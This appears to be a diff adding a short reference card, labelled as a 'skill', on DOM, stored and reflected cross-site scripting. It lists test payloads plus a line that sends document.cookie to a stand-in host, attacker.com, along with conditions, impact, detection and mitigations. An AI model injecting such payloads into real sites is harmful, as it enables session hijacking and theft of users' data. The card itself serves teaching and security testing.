@@ -1,0 +1,12 @@
+Skill: Advanced XSS (DOM/Stored/Reflected)
+Category: Web
+Payloads:
+  - `<svg onload=alert(1)>`
+  - `javascript:alert(1)`
+  - `<details open ontoggle=alert(1)>`
+  - `fetch('https://attacker.com/log?c=' + document.cookie)`
+Conditions: Unsanitized user input reflected in the DOM, stored in a database, or directly in the HTTP response.
+Impact: Session hijacking, unauthorized actions on behalf of the user, sensitive data exfiltration.
+Detection: Fuzzing parameters with XSS payloads and observing execution in a headless browser or through manual analysis of the response.
+Mitigation: Content Security Policy (CSP), proper output encoding, and context-aware sanitization.
+References: OWASP Top 10, PortSwigger Academy.
